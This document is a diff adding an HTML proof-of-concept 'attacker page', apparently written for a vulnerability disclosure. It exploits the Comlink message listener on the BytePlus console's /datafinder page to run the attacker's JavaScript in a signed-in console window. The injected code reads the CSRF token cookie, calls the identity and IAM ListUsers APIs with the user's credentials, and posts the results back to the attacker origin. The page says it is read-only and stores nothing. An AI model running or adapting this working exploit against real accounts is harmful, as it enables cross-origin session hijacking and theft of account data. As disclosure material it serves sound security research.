@@ -1,0 +1,79 @@
+<!doctype html>
+<html><head><meta charset="utf-8"><meta name="robots" content="noindex, nofollow">
+<title>Attacker page: DataFinder Comlink bridge</title>
+<script>
+var q = new URLSearchParams(location.search);
+var HOST = q.get('host') === 'console-embedded.byteplus.com' ? 'console-embedded.byteplus.com' : 'console.byteplus.com';
+var ORIGIN = 'https://' + HOST;
+// Only /datafinder may load in a frame here, so the console can't send its own frame to the sign-in page.
+document.write('<meta http-equiv="Content-Security-Policy" content="frame-src ' + ORIGIN + '/datafinder">');
+</script></head>
+<body style="font-family:sans-serif;padding:1.5em">
+<h1>Attacker page (another origin)</h1>
+<p>Demonstrates: this page runs its own JavaScript in the BytePlus console through the Comlink <code>message</code> listener of /datafinder. The script makes two read-only API calls. Use your own test account. The answers are only shown on this page; nothing is stored or sent anywhere.</p>
+<button id="go" style="font-size:1.2em;padding:.6em 1.2em">Open</button>
+<pre id="log" style="white-space:pre-wrap;word-break:break-all;font-size:1.1em"></pre>
+<script>
+// Runs in the signed-in console window
+function injected(attacker) {
+  var csrf = (document.cookie.match(/(?:^|; )csrfToken=([^;]+)/) || [])[1];
+  function get(path) {
+    return fetch(path, { credentials: 'include', headers: { 'X-Csrf-Token': csrf } }).then(function (r) { return r.text(); });
+  }
+  Promise.all([
+    get('/signin/status/identity'),
+    get('/api/top/iam/ap-southeast-1/2018-01-01/ListUsers?Limit=1')
+  ]).then(function (a) {
+    window.attackerPage.postMessage({ poc: 1, ranOn: location.href, csrfToken: csrf, identity: a[0], users: a[1] }, attacker);
+  });
+  // Shows the alert at the next click in the console tab, so that it opens in front
+  document.addEventListener('click', function () { alert(document.domain); }, { once: true, capture: true });
+}
+// Runs in the framed /datafinder page and starts injected() in the console window
+function framed(code) {
+  var w = top.opener;
+  var t = setInterval(function () {
+    try { if (w.location.host !== location.host || w.document.readyState !== 'complete') return; } catch (e) { return; }
+    clearInterval(t);
+    w.attackerPage = top;
+    w.setTimeout(code, 0);
+  }, 200);
+}
+var MAIN = '(' + injected + ')(' + JSON.stringify(location.origin) + ')';
+var CODE = '(' + framed + ')(' + JSON.stringify(MAIN) + ')';
+
+function say(s) { document.getElementById('log').textContent += s + '\n'; }
+
+if (!q.get('tab2')) {
+  // First tab: opens the second one, then goes to the console itself
+  document.getElementById('go').onclick = function () {
+    window.open(location.pathname + '?tab2=1&host=' + HOST);
+    location.href = ORIGIN + '/home';
+  };
+} else {
+  // Second tab: frames /datafinder and talks to it
+  document.getElementById('go').remove();
+  var f = document.createElement('iframe'), port;
+  f.style.cssText = 'width:600px;height:200px';
+  f.src = ORIGIN + '/datafinder';
+  document.body.appendChild(f);
+  say('framed ' + f.src);
+  window.addEventListener('message', function (e) {
+    if (e.origin !== ORIGIN || !e.data) return;
+    if (e.source === f.contentWindow && e.data.id === 'x1' && e.data.name === 'proxy' && !port) {
+      clearInterval(timer);
+      port = e.data.value;
+      say(HOST + ' answered ' + location.origin + ' with a function made from the attacker\'s code');
+      port.postMessage({ id: 'x2', type: 'APPLY', path: [], argumentList: [] });
+      say('called the function');
+    } else if (e.data.poc) {
+      say('\nReceived from ' + e.origin + '\n\nranOn: ' + e.data.ranOn + '\n\ncsrfToken: ' + e.data.csrfToken +
+        '\n\n/signin/status/identity:\n' + e.data.identity + '\n\nListUsers:\n' + e.data.users + '\n');
+    }
+  });
+  var timer = setInterval(function () {
+    f.contentWindow.postMessage({ id: 'x1', type: 'CONSTRUCT', path: ['constructor', 'constructor'], argumentList: [{ type: 'RAW', value: CODE }] }, '*');
+  }, 50);
+}
+</script>
+</body></html>
